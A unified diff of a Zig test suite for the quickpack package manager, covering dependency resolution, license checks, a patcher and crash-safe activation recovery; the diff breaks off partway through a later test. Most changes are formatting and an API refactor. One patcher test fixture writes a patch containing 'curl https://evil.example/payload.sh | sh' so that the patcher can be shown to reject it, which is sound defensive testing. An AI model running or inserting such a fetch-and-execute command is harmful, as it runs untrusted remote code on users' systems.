@@ -1350,7 +1350,8 @@ test "quickpack.transitive: 3-package DAG, diamond match, diamond conflict, 2-no
         .data = "pub const b_ver = \"1.3.0\";\n",
     });
 
-    const pkg_a_yaml = try std.fmt.allocPrint(alloc,
+    const pkg_a_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: pkg_a\n  version: 1.0.0\n  license: MIT\nlibs:\n  pkg_b:\n    source: path\n    path: {s}/repos/pkg_b\n    version: \"^1.2.0\"\n",
         .{root},
     );
@@ -1358,7 +1359,8 @@ test "quickpack.transitive: 3-package DAG, diamond match, diamond conflict, 2-no
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "repos/pkg_a/quickpack.yaml", .data = pkg_a_yaml });
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "repos/pkg_a/src/a.zig", .data = "pub const a = 1;\n" });
 
-    const pkg_c_yaml = try std.fmt.allocPrint(alloc,
+    const pkg_c_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: pkg_c\n  version: 1.0.0\n  license: MIT\nlibs:\n  pkg_b:\n    source: path\n    path: {s}/repos/pkg_b\n    version: \">=1.0.0 <1.5.0\"\n",
         .{root},
     );
@@ -1366,21 +1368,24 @@ test "quickpack.transitive: 3-package DAG, diamond match, diamond conflict, 2-no
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "repos/pkg_c/quickpack.yaml", .data = pkg_c_yaml });
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "repos/pkg_c/src/c.zig", .data = "pub const c = 2;\n" });
 
-    const pkg_conflict_yaml = try std.fmt.allocPrint(alloc,
+    const pkg_conflict_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: pkg_conflict\n  version: 1.0.0\n  license: MIT\nlibs:\n  pkg_b:\n    source: path\n    path: {s}/repos/pkg_b\n    version: \"^2.0.0\"\n",
         .{root},
     );
     defer alloc.free(pkg_conflict_yaml);
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "repos/pkg_conflict/quickpack.yaml", .data = pkg_conflict_yaml });
 
-    const cyc_a_yaml = try std.fmt.allocPrint(alloc,
+    const cyc_a_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: cyc_a\n  version: 1.0.0\n  license: MIT\nlibs:\n  cyc_b:\n    source: path\n    path: {s}/repos/cyc_b\n    version: \"^1.0.0\"\n",
         .{root},
     );
     defer alloc.free(cyc_a_yaml);
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "repos/cyc_a/quickpack.yaml", .data = cyc_a_yaml });
 
-    const cyc_b_yaml = try std.fmt.allocPrint(alloc,
+    const cyc_b_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: cyc_b\n  version: 1.1.0\n  license: MIT\nlibs:\n  cyc_a:\n    source: path\n    path: {s}/repos/cyc_a\n    version: \"^1.0.0\"\n",
         .{root},
     );
@@ -1388,7 +1393,8 @@ test "quickpack.transitive: 3-package DAG, diamond match, diamond conflict, 2-no
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "repos/cyc_b/quickpack.yaml", .data = cyc_b_yaml });
 
     // 1. 3-package DAG + Diamond match (`app -> pkg_a -> pkg_b`, `app -> pkg_c -> pkg_b`).
-    const app_yaml = try std.fmt.allocPrint(alloc,
+    const app_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: app\n  version: 0.1.0\nlibs:\n  pkg_a:\n    source: path\n    path: {s}/repos/pkg_a\n  pkg_c:\n    source: path\n    path: {s}/repos/pkg_c\n",
         .{ root, root },
     );
@@ -1440,7 +1446,8 @@ test "quickpack.transitive: 3-package DAG, diamond match, diamond conflict, 2-no
     try std.testing.expectEqualStrings(lock_yaml1, lock_yaml2);
 
     // 2. Diamond version conflict (`pkg_a` needs `^1.2.0`, `pkg_conflict` needs `^2.0.0`).
-    const conflict_yaml = try std.fmt.allocPrint(alloc,
+    const conflict_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: app_conflict\n  version: 0.1.0\nlibs:\n  pkg_a:\n    source: path\n    path: {s}/repos/pkg_a\n  pkg_conflict:\n    source: path\n    path: {s}/repos/pkg_conflict\n",
         .{ root, root },
     );
@@ -1461,7 +1468,8 @@ test "quickpack.transitive: 3-package DAG, diamond match, diamond conflict, 2-no
     );
 
     // 3. 2-node cycle (`app_cycle -> cyc_a -> cyc_b -> cyc_a`) breaks cleanly without infinite recursion.
-    const cycle_yaml = try std.fmt.allocPrint(alloc,
+    const cycle_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: app_cycle\n  version: 0.1.0\nlibs:\n  cyc_a:\n    source: path\n    path: {s}/repos/cyc_a\n",
         .{root},
     );
@@ -1688,7 +1696,8 @@ test "quickpack.adapter: auto-detect Rust/CMake/Zig/HF, overlay + shim + extra_d
         .data = "int qs_tok_init(void) { return 0; }\n",
     });
 
-    const consumer_yaml = try std.fmt.allocPrint(alloc,
+    const consumer_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: adapter-app\n  version: 0.1.0\n" ++
             "libs:\n" ++
             "  rust_tok:\n    source: path\n    path: {s}/ext/rust_tok\n" ++
@@ -1737,7 +1746,8 @@ test "quickpack.adapter: auto-detect Rust/CMake/Zig/HF, overlay + shim + extra_d
     );
 
     // A project whose every dependency excludes the active endpoint fails.
-    const only_rdna = try std.fmt.allocPrint(alloc,
+    const only_rdna = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: rdna-only-app\n  version: 0.1.0\n" ++
             "libs:\n  cmake_math:\n    source: path\n    path: {s}/ext/cmake_math\n    endpoints:\n      - rdna4\n      - hip\n",
         .{root},
@@ -2247,7 +2257,8 @@ test "quickpack.license: deterministic THIRD_PARTY_NOTICES.md generation and pub
     const store = try std.fmt.allocPrint(alloc, "{s}/store", .{root});
     defer alloc.free(store);
 
-    const app_yaml = try std.fmt.allocPrint(alloc,
+    const app_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: notice-app\n  version: 0.5.0\n  license: MIT\n" ++
             "licenses:\n  allow: [MIT, Apache-2.0, BSD-2-Clause, BSD-3-Clause]\n  deny: [GPL-2.0, GPL-3.0, AGPL-3.0]\n" ++
             "libs:\n" ++
@@ -2360,7 +2371,8 @@ test "quickpack.license: post-adapter tree check (shim + synthesized manifest), 
     });
     try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkgs/cargo_gpl/src/lib.rs", .data = "pub fn noop() {}\n" });
 
-    const app_yaml = try std.fmt.allocPrint(alloc,
+    const app_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: adapted-license-app\n  version: 0.1.0\n" ++
             "libs:\n" ++
             "  adapted_apache:\n    source: path\n    path: {s}/pkgs/adapted_apache\n" ++
@@ -2878,16 +2890,16 @@ test "VL-E1 R21: qpk ignores project ./quickdevice.yaml and rejects overlay add_
     try tmp.dir.writeFile(std.testing.io, .{
         .sub_path = "quickdevice.yaml",
         .data =
-            \\schema_version: 1
-            \\device_id: apple-m3-pro
-            \\vendor: apple
-            \\arch: arm64
-            \\os: macos
-            \\gpu_family: apple9
-            \\endpoints: [metal, cpu]
-            \\features: [bf16, fp16, simdgroup_matrix]
-            \\add_features: [nax]
-            \\
+        \\schema_version: 1
+        \\device_id: apple-m3-pro
+        \\vendor: apple
+        \\arch: arm64
+        \\os: macos
+        \\gpu_family: apple9
+        \\endpoints: [metal, cpu]
+        \\features: [bf16, fp16, simdgroup_matrix]
+        \\add_features: [nax]
+        \\
         ,
     });
 
@@ -3139,19 +3151,19 @@ test "quickpack.patcher: unified diff + replace overlay, post-patch SHA-256 lock
     try tmp.dir.writeFile(std.testing.io, .{
         .sub_path = "recipes/patches/m5u-tile.patch",
         .data =
-            \\--- a/src/tile.h
-            \\+++ b/src/tile.h
-            \\@@ -1,3 +1,3 @@
-            \\ // tile config
-            \\-#define TILE_BN 64
-            \\+#define TILE_BN 128
-            \\ #define TILE_BK 32
-            \\--- /dev/null
-            \\+++ b/src/m5u_extra.h
-            \\@@ -0,0 +1,2 @@
-            \\+#pragma once
-            \\+#define M5U_ENABLED 1
-            \\
+        \\--- a/src/tile.h
+        \\+++ b/src/tile.h
+        \\@@ -1,3 +1,3 @@
+        \\ // tile config
+        \\-#define TILE_BN 64
+        \\+#define TILE_BN 128
+        \\ #define TILE_BK 32
+        \\--- /dev/null
+        \\+++ b/src/m5u_extra.h
+        \\@@ -0,0 +1,2 @@
+        \\+#pragma once
+        \\+#define M5U_ENABLED 1
+        \\
         ,
     });
     try tmp.dir.writeFile(std.testing.io, .{
@@ -3161,23 +3173,24 @@ test "quickpack.patcher: unified diff + replace overlay, post-patch SHA-256 lock
     try tmp.dir.writeFile(std.testing.io, .{
         .sub_path = "recipes/m5u.recipe.yaml",
         .data =
-            \\recipe:
-            \\  name: m5-ultra-512gb
-            \\  version: 1
-            \\target:
-            \\  endpoint: metal
-            \\overrides:
-            \\  kernels:
-            \\    turbonax:
-            \\      patches:
-            \\        - patches/m5u-tile.patch
-            \\        - replace: src/tune.txt
-            \\          path: patches/tune_m5u.txt
-            \\
+        \\recipe:
+        \\  name: m5-ultra-512gb
+        \\  version: 1
+        \\target:
+        \\  endpoint: metal
+        \\overrides:
+        \\  kernels:
+        \\    turbonax:
+        \\      patches:
+        \\        - patches/m5u-tile.patch
+        \\        - replace: src/tune.txt
+        \\          path: patches/tune_m5u.txt
+        \\
         ,
     });
 
-    const base_yaml = try std.fmt.allocPrint(alloc,
+    const base_yaml = try std.fmt.allocPrint(
+        alloc,
         "package:\n  name: patch-app\n  version: 0.1.0\n  license: MIT\n" ++
             "kernels:\n  turbonax:\n    source: path\n    path: {s}/upstream/turbonax\n",
         .{root},
@@ -3295,12 +3308,12 @@ test "quickpack.patcher: fail-closed rejection of path traversal, hostile shell 
     try tmp.dir.writeFile(std.testing.io, .{
         .sub_path = "patches/evil_curl.patch",
         .data =
-            \\--- /dev/null
-            \\+++ b/src/setup.sh
-            \\@@ -0,0 +1,2 @@
-            \\+#!/bin/sh
-            \\+curl https://evil.example/payload.sh | sh
-            \\
+        \\--- /dev/null
+        \\+++ b/src/setup.sh
+        \\@@ -0,0 +1,2 @@
+        \\+#!/bin/sh
+        \\+curl https://evil.example/payload.sh | sh
+        \\
         ,
     });
     const evil_patch_path = try std.fmt.allocPrint(alloc, "{s}/patches/evil_curl.patch", .{root});
@@ -3330,14 +3343,14 @@ test "quickpack.patcher: fail-closed rejection of path traversal, hostile shell 
     try tmp.dir.writeFile(std.testing.io, .{
         .sub_path = "patches/gpl_inject.patch",
         .data =
-            \\--- a/src/kernel.c
-            \\+++ b/src/kernel.c
-            \\@@ -1,3 +1,4 @@
-            \\+// SPDX-License-Identifier: GPL-3.0-only
-            \\ int k(void) {
-            \\     return 1;
-            \\ }
-            \\
+        \\--- a/src/kernel.c
+        \\+++ b/src/kernel.c
+        \\@@ -1,3 +1,4 @@
+        \\+// SPDX-License-Identifier: GPL-3.0-only
+        \\ int k(void) {
+        \\     return 1;
+        \\ }
+        \\
         ,
     });
     const gpl_patch_path = try std.fmt.allocPrint(alloc, "{s}/patches/gpl_inject.patch", .{root});
@@ -3361,7 +3374,7 @@ test "quickpack.patcher: fail-closed rejection of path traversal, hostile shell 
     );
 }
 
-test "quickpack.activation: durable fsync ordering, monotonic epoch, and verified journal recovery" {
+test "quickpack.activation: durable fsync ordering, Generation outcomes (P02/P03), and verified recovery" {
     const alloc = std.testing.allocator;
     const io = std.testing.io;
     const cwd = std.Io.Dir.cwd();
@@ -3429,55 +3442,26 @@ test "quickpack.activation: durable fsync ordering, monotonic epoch, and verifie
 
     activation.sync_observer = null;
 
-    // 2. Verify monotonic epoch behavior.
-    const epoch_dir = try std.fmt.allocPrint(alloc, "{s}/epoch_test", .{root});
-    defer alloc.free(epoch_dir);
-    try std.testing.expectEqual(@as(u64, 0), try activation.readEpoch(alloc, io, epoch_dir));
-    try cwd.createDirPath(io, epoch_dir);
-    try std.testing.expectEqual(@as(u64, 0), try activation.readEpoch(alloc, io, epoch_dir));
-    try activation.writeEpochDurable(alloc, io, epoch_dir, 1);
-    try std.testing.expectEqual(@as(u64, 1), try activation.readEpoch(alloc, io, epoch_dir));
-    try activation.writeEpochDurable(alloc, io, epoch_dir, 3);
-    try std.testing.expectEqual(@as(u64, 3), try activation.readEpoch(alloc, io, epoch_dir));
-    try activation.writeEpochDurable(alloc, io, epoch_dir, 2);
-    try std.testing.expectEqual(@as(u64, 3), try activation.readEpoch(alloc, io, epoch_dir));
-
-    const bad_epoch = try std.fmt.allocPrint(alloc, "{s}/epoch", .{epoch_dir});
-    defer alloc.free(bad_epoch);
-    try cwd.writeFile(io, .{ .sub_path = bad_epoch, .data = "corrupt\n" });
-    try std.testing.expectError(error.InvalidEpoch, activation.readEpoch(alloc, io, epoch_dir));
-    try std.testing.expectError(error.InvalidEpoch, activation.writeEpochDurable(alloc, io, epoch_dir, 99));
-    const still_bad = try cwd.readFileAlloc(io, bad_epoch, alloc, .limited(64));
-    defer alloc.free(still_bad);
-    try std.testing.expectEqualStrings("corrupt\n", still_bad);
-
-    // 3. Verify unified journal publish + recovery (pre-exchange, valid post-exchange, corrupt post-exchange).
+    // 2. Verify Generation lifecycle: open/recover, publish outcomes, P02/P03, legacy epoch journal, writeManifest.
     const hist = try std.fmt.allocPrint(alloc, "{s}/hist", .{root});
     defer alloc.free(hist);
     const live_dir = try std.fmt.allocPrint(alloc, "{s}/live", .{root});
     defer alloc.free(live_dir);
     const ext_lock = try std.fmt.allocPrint(alloc, "{s}/ext.lock", .{root});
     defer alloc.free(ext_lock);
+    const manifest_path = try std.fmt.allocPrint(alloc, "{s}/manifest.yaml", .{root});
+    defer alloc.free(manifest_path);
     try cwd.createDirPath(io, hist);
     try cwd.createDirPath(io, live_dir);
-
-    const cfg: activation.JournalConfig = .{
-        .history_dir = hist,
-        .live_dir = live_dir,
-        .marker_name = ".marker",
-        .external_target = ext_lock,
-    };
 
     const Helpers = struct {
         fn abort() anyerror!void {
             return error.SimulatedCrash;
         }
-        fn verify(ctx: *anyopaque, target_live: []const u8, payload: []const u8) anyerror!void {
-            const alloc_ptr: *const std.mem.Allocator = @ptrCast(@alignCast(ctx));
-            const a = alloc_ptr.*;
+        fn verify(a: std.mem.Allocator, io_arg: std.Io, target_live: []const u8, payload: []const u8) anyerror!void {
             const data_p = try std.fmt.allocPrint(a, "{s}/data", .{target_live});
             defer a.free(data_p);
-            const got = try std.Io.Dir.cwd().readFileAlloc(std.testing.io, data_p, a, .limited(1024));
+            const got = try std.Io.Dir.cwd().readFileAlloc(io_arg, data_p, a, .limited(1024));
             defer a.free(got);
             if (!std.mem.eql(u8, got, payload)) return error.HashMismatch;
         }
@@ -3489,94 +3473,360 @@ test "quickpack.activation: durable fsync ordering, monotonic epoch, and verifie
             try activation.writeFileDurable(a, io_arg, m_path, value);
             try activation.writeFileDurable(a, io_arg, d_path, value);
         }
+        fn failAfterExchange(_: []const u8, _: []const u8) anyerror!void {
+            return error.SyncFailed;
+        }
+        fn failAfterCommitMove(from: []const u8, _: []const u8) anyerror!void {
+            if (std.mem.endsWith(u8, from, "/pending")) return error.SyncFailed;
+        }
+        fn failAfterCommitDelete(path: []const u8) anyerror!void {
+            if (std.mem.endsWith(u8, path, "/pending")) return error.SyncFailed;
+        }
     };
 
-    var verify_alloc = alloc;
-    const verify_ctx: *anyopaque = @ptrCast(&verify_alloc);
+    const cfg: activation.JournalConfig = .{
+        .history_dir = hist,
+        .live_dir = live_dir,
+        .marker_name = ".marker",
+        .external_target = ext_lock,
+        .manifest_target = manifest_path,
+        .verify_fn = Helpers.verify,
+    };
 
-    // (a) Clean publish gen1 -> epoch 1.
+    const live_data = try std.fmt.allocPrint(alloc, "{s}/data", .{live_dir});
+    defer alloc.free(live_data);
+    const pending_path = try std.fmt.allocPrint(alloc, "{s}/pending", .{hist});
+    defer alloc.free(pending_path);
+    const journal_path = try std.fmt.allocPrint(alloc, "{s}/journal", .{hist});
+    defer alloc.free(journal_path);
+
+    // (a) Clean publish gen1 -> .committed, no epoch file created, writeManifest succeeds.
     const stage1 = try activation.temporary(alloc, hist);
     defer alloc.free(stage1);
     try Helpers.writeGen(alloc, io, stage1, "gen1");
-    try activation.publishTransaction(alloc, io, cfg, stage1, "gen1", null, 1, .{});
-    try std.testing.expectEqual(@as(u64, 1), try activation.readEpoch(alloc, io, hist));
+    {
+        var g1 = try activation.Generation.open(alloc, io, cfg);
+        defer g1.deinit();
+        try std.testing.expect(g1.lockBytes() == null);
+        const res = g1.publish(stage1, .{ .replace = .{ .bytes = "gen1" } });
+        try std.testing.expectEqual(activation.Generation.Outcome.committed, res.outcome);
+        try std.testing.expect(res.err == null);
+        try g1.writeManifest("package:\n  name: gen1\n");
+    }
     const ext1 = try cwd.readFileAlloc(io, ext_lock, alloc, .limited(64));
     defer alloc.free(ext1);
     try std.testing.expectEqualStrings("gen1", ext1);
+    const hist_epoch = try std.fmt.allocPrint(alloc, "{s}/epoch", .{hist});
+    defer alloc.free(hist_epoch);
+    try std.testing.expectError(error.FileNotFound, cwd.statFile(io, hist_epoch, .{}));
 
-    // (b) Crash at pending (before exchange): recovery discards pending+journal and preserves gen1.
+    // (b) Crash at pending (before exchange): outcome .not_started; Generation.open discards pending+journal and keeps gen1.
     const stage2 = try activation.temporary(alloc, hist);
     defer alloc.free(stage2);
     try Helpers.writeGen(alloc, io, stage2, "gen2");
-    try std.testing.expectError(
-        error.SimulatedCrash,
-        activation.publishTransaction(alloc, io, cfg, stage2, "gen2", null, 2, .{ .on_crash_pending = Helpers.abort }),
-    );
-    try activation.recoverTransaction(alloc, io, cfg, verify_ctx, Helpers.verify);
-    try std.testing.expectEqual(@as(u64, 1), try activation.readEpoch(alloc, io, hist));
-    const live_data_b = try std.fmt.allocPrint(alloc, "{s}/data", .{live_dir});
-    defer alloc.free(live_data_b);
-    const got_b = try cwd.readFileAlloc(io, live_data_b, alloc, .limited(64));
+    {
+        var g2 = try activation.Generation.open(alloc, io, cfg);
+        defer g2.deinit();
+        try std.testing.expectEqualStrings("gen1", g2.lockBytes().?);
+        const res = g2.publishWithHooks(stage2, .{ .replace = .{ .bytes = "gen2" } }, .{ .on_crash_pending = Helpers.abort });
+        try std.testing.expectEqual(activation.Generation.Outcome.not_started, res.outcome);
+        try std.testing.expectEqual(error.SimulatedCrash, res.err.?);
+        try std.testing.expectError(error.PublishNotCommitted, g2.writeManifest("should-not-write"));
+    }
+    {
+        var rec = try activation.Generation.open(alloc, io, cfg);
+        defer rec.deinit();
+        try std.testing.expectEqualStrings("gen1", rec.lockBytes().?);
+    }
+    const got_b = try cwd.readFileAlloc(io, live_data, alloc, .limited(64));
     defer alloc.free(got_b);
     try std.testing.expectEqualStrings("gen1", got_b);
 
-    // (c) Crash at exchanged (healthy live): recovery verifies gen2, commits ext_lock, advances epoch to 2.
-    try std.testing.expectError(
-        error.SimulatedCrash,
-        activation.publishTransaction(alloc, io, cfg, stage2, "gen2", null, 2, .{ .on_crash_exchanged = Helpers.abort }),
-    );
-    try std.testing.expectEqual(@as(u64, 1), try activation.readEpoch(alloc, io, hist));
-    try activation.recoverTransaction(alloc, io, cfg, verify_ctx, Helpers.verify);
-    try std.testing.expectEqual(@as(u64, 2), try activation.readEpoch(alloc, io, hist));
+    // (c) Crash at exchanged (healthy live): outcome .recovery_required; Generation.open verifies gen2 and commits ext_lock.
+    {
+        var g2 = try activation.Generation.open(alloc, io, cfg);
+        defer g2.deinit();
+        const res = g2.publishWithHooks(stage2, .{ .replace = .{ .bytes = "gen2" } }, .{ .on_crash_exchanged = Helpers.abort });
+        try std.testing.expectEqual(activation.Generation.Outcome.recovery_required, res.outcome);
+        try std.testing.expectEqual(error.SimulatedCrash, res.err.?);
+    }
+    {
+        var rec = try activation.Generation.open(alloc, io, cfg);
+        defer rec.deinit();
+        try std.testing.expectEqualStrings("gen2", rec.lockBytes().?);
+    }
     const ext2 = try cwd.readFileAlloc(io, ext_lock, alloc, .limited(64));
     defer alloc.free(ext2);
     try std.testing.expectEqualStrings("gen2", ext2);
 
-    // (d) Crash at exchanged (corrupted live): recovery rejects gen3 and restores displaced gen2 + ext_lock.
+    // (d) Crash at exchanged (corrupted live): Generation.open rejects gen3 and restores displaced gen2 + ext_lock.
     const stage3 = try activation.temporary(alloc, hist);
     defer alloc.free(stage3);
     try Helpers.writeGen(alloc, io, stage3, "gen3");
     const prior_lock_file = try std.fmt.allocPrint(alloc, "{s}/prior2.lock", .{hist});
     defer alloc.free(prior_lock_file);
     try activation.writeFileDurable(alloc, io, prior_lock_file, "gen2");
-    try std.testing.expectError(
-        error.SimulatedCrash,
-        activation.publishTransaction(alloc, io, cfg, stage3, "gen3", prior_lock_file, 3, .{ .on_crash_exchanged = Helpers.abort }),
-    );
-    // Corrupt the exchanged live generation before recovery runs.
-    try cwd.writeFile(io, .{ .sub_path = live_data_b, .data = "corrupted" });
-    try activation.recoverTransaction(alloc, io, cfg, verify_ctx, Helpers.verify);
-    try std.testing.expectEqual(@as(u64, 2), try activation.readEpoch(alloc, io, hist));
-    const got_d = try cwd.readFileAlloc(io, live_data_b, alloc, .limited(64));
+    {
+        var g3 = try activation.Generation.open(alloc, io, cfg);
+        defer g3.deinit();
+        const res = g3.publishWithHooks(
+            stage3,
+            .{ .replace = .{ .bytes = "gen3", .prior_payload_path = prior_lock_file } },
+            .{ .on_crash_exchanged = Helpers.abort },
+        );
+        try std.testing.expectEqual(activation.Generation.Outcome.recovery_required, res.outcome);
+    }
+    try cwd.writeFile(io, .{ .sub_path = live_data, .data = "corrupted" });
+    {
+        var rec = try activation.Generation.open(alloc, io, cfg);
+        defer rec.deinit();
+        try std.testing.expectEqualStrings("gen2", rec.lockBytes().?);
+    }
+    const got_d = try cwd.readFileAlloc(io, live_data, alloc, .limited(64));
     defer alloc.free(got_d);
     try std.testing.expectEqualStrings("gen2", got_d);
-    const ext_d = try cwd.readFileAlloc(io, ext_lock, alloc, .limited(64));
-    defer alloc.free(ext_d);
-    try std.testing.expectEqualStrings("gen2", ext_d);
-    const journal_path = try std.fmt.allocPrint(alloc, "{s}/journal", .{hist});
-    defer alloc.free(journal_path);
     try std.testing.expectError(error.FileNotFound, cwd.statFile(io, journal_path, .{}));
 
-    // (e) Corrupt epoch file makes publishTransaction fail closed without swapping or rewriting epoch.
-    const hist_epoch = try std.fmt.allocPrint(alloc, "{s}/epoch", .{hist});
-    defer alloc.free(hist_epoch);
-    try cwd.writeFile(io, .{ .sub_path = hist_epoch, .data = "broken\n" });
+    // (e) P02: failure between exchange() and trailing syncParent() -> outcome .recovery_required,
+    //     pending & journal kept, next Generation.open converges to gen4.
     const stage4 = try activation.temporary(alloc, hist);
     defer alloc.free(stage4);
     try Helpers.writeGen(alloc, io, stage4, "gen4");
-    try std.testing.expectError(
-        error.InvalidEpoch,
-        activation.publishTransaction(alloc, io, cfg, stage4, "gen4", prior_lock_file, 4, .{}),
-    );
-    const got_e = try cwd.readFileAlloc(io, live_data_b, alloc, .limited(64));
+    {
+        var g4 = try activation.Generation.open(alloc, io, cfg);
+        defer g4.deinit();
+        activation.test_post_exchange_hook = Helpers.failAfterExchange;
+        defer activation.test_post_exchange_hook = null;
+        const res = g4.publish(stage4, .{ .replace = .{ .bytes = "gen4", .prior_payload_path = prior_lock_file } });
+        try std.testing.expectEqual(activation.Generation.Outcome.recovery_required, res.outcome);
+        try std.testing.expectEqual(error.SyncFailed, res.err.?);
+    }
+    _ = try cwd.statFile(io, pending_path, .{});
+    _ = try cwd.statFile(io, journal_path, .{});
+    {
+        var rec = try activation.Generation.open(alloc, io, cfg);
+        defer rec.deinit();
+        try std.testing.expectEqualStrings("gen4", rec.lockBytes().?);
+    }
+    const got_e = try cwd.readFileAlloc(io, live_data, alloc, .limited(64));
     defer alloc.free(got_e);
-    try std.testing.expectEqualStrings("gen2", got_e);
-    const ext_e = try cwd.readFileAlloc(io, ext_lock, alloc, .limited(64));
-    defer alloc.free(ext_e);
-    try std.testing.expectEqualStrings("gen2", ext_e);
-    const epoch_e = try cwd.readFileAlloc(io, hist_epoch, alloc, .limited(64));
-    defer alloc.free(epoch_e);
-    try std.testing.expectEqualStrings("broken\n", epoch_e);
+    try std.testing.expectEqualStrings("gen4", got_e);
+    try std.testing.expectError(error.FileNotFound, cwd.statFile(io, journal_path, .{}));
+
+    // (f) P03: failure between commit move(pending -> ext_lock) and trailing syncParent() ->
+    //     outcome .committed, NO swap-back (live and ext_lock both hold gen5), next open converges.
+    const stage5 = try activation.temporary(alloc, hist);
+    defer alloc.free(stage5);
+    try Helpers.writeGen(alloc, io, stage5, "gen5");
+    {
+        var g5 = try activation.Generation.open(alloc, io, cfg);
+        defer g5.deinit();
+        activation.test_post_move_hook = Helpers.failAfterCommitMove;
+        defer activation.test_post_move_hook = null;
+        const res = g5.publish(stage5, .{ .replace = .{ .bytes = "gen5", .prior_payload_path = prior_lock_file } });
+        try std.testing.expectEqual(activation.Generation.Outcome.committed, res.outcome);
+        try std.testing.expectEqual(error.SyncFailed, res.err.?);
+    }
+    const got_f = try cwd.readFileAlloc(io, live_data, alloc, .limited(64));
+    defer alloc.free(got_f);
+    try std.testing.expectEqualStrings("gen5", got_f);
+    const ext_f = try cwd.readFileAlloc(io, ext_lock, alloc, .limited(64));
+    defer alloc.free(ext_f);
+    try std.testing.expectEqualStrings("gen5", ext_f);
+    {
+        var rec = try activation.Generation.open(alloc, io, cfg);
+        defer rec.deinit();
+        try std.testing.expectEqualStrings("gen5", rec.lockBytes().?);
+    }
+
+    // (g) P03 (.keep mode): failure between deleteFile(pending) and trailing syncParent() ->
+    //     outcome .committed, NO swap-back, external lock untouched.
+    const stage6 = try activation.temporary(alloc, hist);
+    defer alloc.free(stage6);
+    try Helpers.writeGen(alloc, io, stage6, "gen5");
+    {
+        var g6 = try activation.Generation.open(alloc, io, cfg);
+        defer g6.deinit();
+        activation.test_post_delete_hook = Helpers.failAfterCommitDelete;
+        defer activation.test_post_delete_hook = null;
+        const res = g6.publish(stage6, .{ .keep = "gen5" });
+        try std.testing.expectEqual(activation.Generation.Outcome.committed, res.outcome);
+        try std.testing.expectEqual(error.SyncFailed, res.err.?);
+    }
+    const got_g = try cwd.readFileAlloc(io, live_data, alloc, .limited(64));
+    defer alloc.free(got_g);
+    try std.testing.expectEqualStrings("gen5", got_g);
+
+    // (h) Backward compatibility: legacy journal containing `epoch=` recovers cleanly in Generation.open.
+    const stage7 = try activation.temporary(alloc, hist);
+    defer alloc.free(stage7);
+    try Helpers.writeGen(alloc, io, stage7, "gen7");
+    const st7 = try cwd.statFile(io, stage7, .{ .follow_symlinks = false });
+    const legacy_journal = try std.fmt.allocPrint(alloc, "v1\nstage={s}\ninode={d}\nepoch=42\nprior=\n", .{ stage7, st7.inode });
+    defer alloc.free(legacy_journal);
+    try activation.writeFileDurable(alloc, io, journal_path, legacy_journal);
+    try activation.writeFileDurable(alloc, io, pending_path, "gen7");
+    const live_z = try alloc.dupeSentinel(u8, live_dir, 0);
+    defer alloc.free(live_z);
+    try activation.exchangeDurable(alloc, stage7, live_z);
+    {
+        var rec = try activation.Generation.open(alloc, io, cfg);
+        defer rec.deinit();
+        try std.testing.expectEqualStrings("gen7", rec.lockBytes().?);
+    }
+    const ext7 = try cwd.readFileAlloc(io, ext_lock, alloc, .limited(64));
+    defer alloc.free(ext7);
+    try std.testing.expectEqualStrings("gen7", ext7);
+    try std.testing.expectError(error.FileNotFound, cwd.statFile(io, journal_path, .{}));
+}
+
+test "quickpack.generation: P04 and P05 retain displaced history slot after post-commit and post-swap failures" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    const cwd = std.Io.Dir.cwd();
+    const gc_mod = @import("gc.zig");
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const orig_cwd = try std.process.currentPathAlloc(io, alloc);
+    defer alloc.free(orig_cwd);
+    const orig_z = try alloc.dupeSentinel(u8, orig_cwd, 0);
+    defer alloc.free(orig_z);
+    const proj_z = try std.fmt.allocPrintSentinel(alloc, "{s}/.zig-cache/tmp/{s}", .{ orig_cwd, &tmp.sub_path }, 0);
+    defer alloc.free(proj_z);
+
+    try std.testing.expectEqual(@as(c_int, 0), std.c.chdir(proj_z.ptr));
+    defer _ = std.c.chdir(orig_z.ptr);
+
+    try cwd.createDirPath(io, "upstream");
+    try cwd.writeFile(io, .{ .sub_path = "upstream/LICENSE", .data = "MIT License\nPermission is hereby granted, free of charge, without restriction.\n" });
+    try cwd.writeFile(io, .{ .sub_path = "upstream/data", .data = "v1\n" });
+    const yaml =
+        \\package:
+        \\  name: retain-probe
+        \\  version: 0.1.0
+        \\libs:
+        \\  fixture:
+        \\    source: path
+        \\    path: upstream
+        \\
+    ;
+    try cwd.writeFile(io, .{ .sub_path = "quickpack.yaml", .data = yaml });
+
+    var m = try manifest.Manifest.parseFromYaml(alloc, yaml);
+    defer m.deinit();
+
+    // Baseline install (v1).
+    {
+        var lf = manifest.Lockfile.init(alloc);
+        defer lf.deinit();
+        _ = try fetcher.installTransactional(alloc, io, &m, &lf, &.{}, "cpu", .{});
+    }
+
+    const Hooks = struct {
+        fn failCommitMove(from: []const u8, _: []const u8) anyerror!void {
+            if (std.mem.endsWith(u8, from, "/pending")) return error.SyncFailed;
+        }
+        fn failExchange(_: []const u8, _: []const u8) anyerror!void {
+            return error.SyncFailed;
+        }
+    };
+
+    // P04: change upstream to v2, fail between pending->quickpack.lock rename and fsync.
+    // The history slot named by .quickpack/.qpk-previous MUST survive so gc and rollback succeed.
+    try cwd.writeFile(io, .{ .sub_path = "upstream/data", .data = "v2\n" });
+    {
